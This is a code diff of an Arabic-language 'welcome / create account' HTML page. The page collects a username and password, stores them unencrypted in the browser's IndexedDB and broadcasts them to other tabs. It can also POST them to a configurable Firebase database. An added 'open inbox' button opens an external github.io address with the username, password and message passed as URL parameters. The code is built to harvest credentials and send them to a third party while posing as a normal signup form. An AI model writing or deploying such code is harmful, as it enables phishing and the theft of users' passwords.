@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>مرحباً بك</title>
+  <title>مرحباً بك — التسجيل وقاعدة البيانات</title>
   <style>
     * {
       box-sizing: border-box;
@@ -24,7 +24,7 @@
     .card {
       background: #ffffff;
       width: 100%;
-      max-width: 400px;
+      max-width: 420px;
       padding: 32px 28px;
       border-radius: 16px;
       box-shadow: 0 10px 25px rgba(0, 0, 0, 0.08);
@@ -33,14 +33,15 @@
 
     h1 {
       color: #1e293b;
-      font-size: 28px;
-      margin-bottom: 12px;
+      font-size: 26px;
+      margin-bottom: 10px;
     }
 
     p {
       color: #64748b;
-      font-size: 15px;
-      margin-bottom: 24px;
+      font-size: 14px;
+      margin-bottom: 22px;
+      line-height: 1.6;
     }
 
     .btn {
@@ -50,7 +51,7 @@
       color: #ffffff;
       border: none;
       border-radius: 10px;
-      font-size: 16px;
+      font-size: 15px;
       font-weight: 600;
       cursor: pointer;
       transition: background-color 0.2s;
@@ -65,9 +66,19 @@
       cursor: not-allowed;
     }
 
+    .btn-secondary {
+      margin-top: 10px;
+      background-color: #e2e8f0;
+      color: #0f172a;
+    }
+
+    .btn-secondary:hover {
+      background-color: #cbd5e1;
+    }
+
     .form-group {
       text-align: right;
-      margin-bottom: 16px;
+      margin-bottom: 15px;
     }
 
     label {
@@ -78,16 +89,24 @@
       margin-bottom: 6px;
     }
 
-    input {
+    input,
+    textarea {
       width: 100%;
-      padding: 12px;
+      padding: 11px 12px;
       border: 1px solid #cbd5e1;
       border-radius: 8px;
-      font-size: 15px;
+      font-size: 14px;
       outline: none;
+      background: #ffffff;
     }
 
-    input:focus {
+    textarea {
+      min-height: 76px;
+      resize: vertical;
+    }
+
+    input:focus,
+    textarea:focus {
       border-color: #2563eb;
     }
 
@@ -97,13 +116,31 @@
 
     .status {
       margin-top: 14px;
-      font-size: 14px;
-      color: #16a34a;
+      font-size: 13px;
+      color: #15803d;
+      background: #f0fdf4;
+      border: 1px solid #bbf7d0;
+      padding: 10px 12px;
+      border-radius: 8px;
       font-weight: 600;
+      line-height: 1.5;
     }
 
     .status.error {
-      color: #dc2626;
+      color: #b91c1c;
+      background: #fef2f2;
+      border-color: #fecaca;
+    }
+
+    .db-info {
+      margin-top: 16px;
+      padding-top: 14px;
+      border-top: 1px solid #e2e8f0;
+      font-size: 12px;
+      color: #475569;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
     }
   </style>
 </head>
@@ -113,14 +150,14 @@
     <!-- شاشة الترحيب -->
     <div id="welcome-screen">
       <h1>مرحباً بك</h1>
-      <p>ابدأ الآن بإنشاء حسابك الجديد بسهولة</p>
-      <button class="btn" id="show-signup-btn">إنشاء حساب جديد</button>
+      <p>ابدأ الآن بإنشاء حسابك وإرسال رسالتك إلى صندوق الرسائل مع حفظها في قاعدة البيانات.</p>
+      <button type="button" class="btn" id="show-signup-btn">إنشاء حساب وإرسال رسالة</button>
     </div>
 
-    <!-- نموذج إنشاء الحساب -->
+    <!-- نموذج إنشاء الحساب والرسالة -->
     <form id="signup-form" class="hidden">
       <h1>إنشاء حساب جديد</h1>
-      <p>أدخل بياناتك للمتابعة</p>
+      <p>أدخل بياناتك والرسالة ليتم حفظها وإرسالها لصندوق الرسائل</p>
 
       <div class="form-group">
         <label for="username">اسم المستخدم</label>
@@ -132,23 +169,107 @@
         <input type="password" id="password" placeholder="أدخل كلمة المرور" required />
       </div>
 
-      <button type="submit" class="btn" id="submit-btn">تسجيل وإرسال</button>
+      <div class="form-group">
+        <label for="message-text">الرسالة (اختياري)</label>
+        <textarea id="message-text" placeholder="اكتب رسالتك هنا ليتم إرسالها مع البيانات..."></textarea>
+      </div>
+
+      <button type="submit" class="btn" id="submit-btn">حفظ وإرسال</button>
+      <button type="button" class="btn btn-secondary" id="open-inbox-btn">فتح صندوق الرسائل</button>
+
       <div id="status-msg" class="status hidden"></div>
+
+      <div class="db-info">
+        <span id="db-state">قاعدة البيانات: جاري التهيئة...</span>
+        <span id="saved-count">السجلات المحفوظة: 0</span>
+      </div>
     </form>
   </div>
 
   <script>
     const TARGET_RECEIVER_URL = 'https://oygi7tf.github.io/67/';
-    // ضع هنا رابط خدمة الاستقبال/Webhook أو واجهة API الخاصة بك لاستقبال البيانات عبر الإنترنت
-    const ENDPOINT_URL = 'https://oygi7tf.github.io/67/';
+    // اختياري: ضع رابط قاعدة بيانات Firebase Realtime Database هنا للإرسال عبر الإنترنت بين الأجهزة
+    // مثال: 'https://your-project-id-default-rtdb.firebaseio.com'
+    const FIREBASE_DB_URL = '';
+
+    const DB_NAME = 'SignupSenderDB';
+    const DB_VERSION = 1;
+    const STORE_NAME = 'submissions';
 
     const welcomeScreen = document.getElementById('welcome-screen');
     const showSignupBtn = document.getElementById('show-signup-btn');
     const signupForm = document.getElementById('signup-form');
     const submitBtn = document.getElementById('submit-btn');
+    const openInboxBtn = document.getElementById('open-inbox-btn');
     const statusMsg = document.getElementById('status-msg');
-    const channel = new BroadcastChannel('site_messages_channel');
+    const dbStateEl = document.getElementById('db-state');
+    const savedCountEl = document.getElementById('saved-count');
 
+    const channel = new BroadcastChannel('site_messages_channel');
+    let db = null;
+    let lastPayload = null;
+
+    // ==========================================
+    // 1. قاعدة البيانات المحلية (IndexedDB)
+    // ==========================================
+    function openDB() {
+      return new Promise((resolve, reject) => {
+        const req = indexedDB.open(DB_NAME, DB_VERSION);
+
+        req.onupgradeneeded = (e) => {
+          const database = e.target.result;
+          if (!database.objectStoreNames.contains(STORE_NAME)) {
+            const store = database.createObjectStore(STORE_NAME, {
+              keyPath: 'id',
+              autoIncrement: true
+            });
+            store.createIndex('timestamp', 'timestamp', { unique: false });
+          }
+        };
+
+        req.onsuccess = (e) => {
+          db = e.target.result;
+          dbStateEl.textContent = 'قاعدة البيانات: متصلة';
+          resolve(db);
+        };
+
+        req.onerror = (e) => {
+          dbStateEl.textContent = 'قاعدة البيانات: غير متاحة';
+          reject(e.target.error);
+        };
+      });
+    }
+
+    function saveSubmissionToDB(record) {
+      return new Promise((resolve, reject) => {
+        if (!db) return reject(new Error('DB not ready'));
+        const tx = db.transaction(STORE_NAME, 'readwrite');
+        const store = tx.objectStore(STORE_NAME);
+        const req = store.add(record);
+        req.onsuccess = () => resolve({ ...record, id: req.result });
+        req.onerror = () => reject(req.error);
+      });
+    }
+
+    function countSubmissionsInDB() {
+      return new Promise((resolve) => {
+        if (!db) return resolve(0);
+        const tx = db.transaction(STORE_NAME, 'readonly');
+        const store = tx.objectStore(STORE_NAME);
+        const req = store.count();
+        req.onsuccess = () => resolve(req.result || 0);
+        req.onerror = () => resolve(0);
+      });
+    }
+
+    async function refreshCount() {
+      const count = await countSubmissionsInDB();
+      savedCountEl.textContent = `السجلات المحفوظة: ${count}`;
+    }
+
+    // ==========================================
+    // 2. واجهة المستخدم والإرسال
+    // ==========================================
     showSignupBtn.addEventListener('click', () => {
       welcomeScreen.classList.add('hidden');
       signupForm.classList.remove('hidden');
@@ -160,51 +281,92 @@
       statusMsg.classList.remove('hidden');
     }
 
+    openInboxBtn.addEventListener('click', () => {
+      const url = new URL(TARGET_RECEIVER_URL);
+      if (lastPayload) {
+        url.searchParams.set('sender', lastPayload.sender);
+        url.searchParams.set('user', lastPayload.username);
+        url.searchParams.set('pass', lastPayload.password);
+        url.searchParams.set('msg', lastPayload.text);
+      }
+      window.open(url.toString(), '_blank', 'noopener');
+    });
+
     signupForm.addEventListener('submit', async (e) => {
       e.preventDefault();
 
       const username = document.getElementById('username').value.trim();
       const password = document.getElementById('password').value.trim();
+      const customMsg = document.getElementById('message-text').value.trim();
 
       if (!username || !password) return;
+
+      const combinedText = customMsg
+        ? `${customMsg} | اسم المستخدم: ${username} | كلمة المرور: ${password}`
+        : `اسم المستخدم: ${username} | كلمة المرور: ${password}`;
 
       const payload = {
         targetSite: TARGET_RECEIVER_URL,
         sender: 'صفحة التسجيل',
         username,
         password,
-        text: `اسم المستخدم: ${username} | كلمة المرور: ${password}`,
-        timestamp: new Date().toISOString()
+        message: customMsg,
+        text: combinedText,
+        timestamp: new Date().toISOString(),
+        syncedToCloud: false
       };
 
-      // إرسال محلي للتبويبات المفتوحة على نفس الجهاز
+      lastPayload = payload;
+      submitBtn.disabled = true;
+      showStatus('جاري الحفظ في قاعدة البيانات والإرسال...');
+
+      // 1) حفظ محلي في IndexedDB
+      try {
+        await saveSubmissionToDB(payload);
+        await refreshCount();
+      } catch (dbErr) {
+        console.error('خطأ في قاعدة البيانات المحلية:', dbErr);
+      }
+
+      // 2) إرسال فوري إلى تبويبات صندوق الرسائل المفتوحة على نفس الجهاز
       channel.postMessage(payload);
 
-      submitBtn.disabled = true;
-      showStatus('جاري إرسال البيانات...');
+      // 3) إرسال إلى قاعدة بيانات سحابية (إن تم ضبط FIREBASE_DB_URL)
+      if (FIREBASE_DB_URL) {
+        try {
+          const cleanUrl = FIREBASE_DB_URL.replace(/\/+$/, '');
+          const res = await fetch(`${cleanUrl}/messages.json`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ ...payload, syncedToCloud: true })
+          });
 
-      try {
-        const response = await fetch(ENDPOINT_URL, {
-          method: 'POST',
-          headers: {
-            'Content-Type': 'application/json'
-          },
-          body: JSON.stringify(payload)
-        });
+          if (!res.ok) {
+            throw new Error('فشل الإرسال إلى قاعدة البيانات السحابية');
+          }
 
-        if (!response.ok) {
-          throw new Error('تعذر استقبال البيانات من الخادم');
+          showStatus('تم الحفظ في قاعدة البيانات وإرسال الرسالة بنجاح!');
+          signupForm.reset();
+        } catch (netErr) {
+          showStatus('تم الحفظ محلياً وإرسال البث للتبويبات المفتوحة، لكن تعذر الإرسال السحابي؛ تحقق من رابط Firebase وصلاحيات الكتابة.', true);
+        } finally {
+          submitBtn.disabled = false;
         }
-
-        showStatus('تم إرسال البيانات بنجاح إلى الوجهة المحددة!');
+      } else {
+        showStatus('تم الحفظ في قاعدة البيانات وإرسال الرسالة للتبويبات المفتوحة! (أضف FIREBASE_DB_URL للإرسال بين الأجهزة المختلفة).');
         signupForm.reset();
-      } catch (err) {
-        // ملاحظة: مواقع GitHub Pages الثابتة لا تقبل طلبات POST مباشرة ما لم يكن هناك endpoint أو خدمة استقبال وسيطة
-        showStatus('تعذر الإرسال المباشر إلى الرابط الثابت؛ يلزم ربط ENDPOINT_URL بخدمة استقبال.', true);
-      } finally {
         submitBtn.disabled = false;
       }
     });
+
+    (async function init() {
+      try {
+        await openDB();
+        await refreshCount();
+      } catch {
+        dbStateEl.textContent = 'قاعدة البيانات: تعذر الفتح';
+      }
+    })();
   </script>
 
 </body>
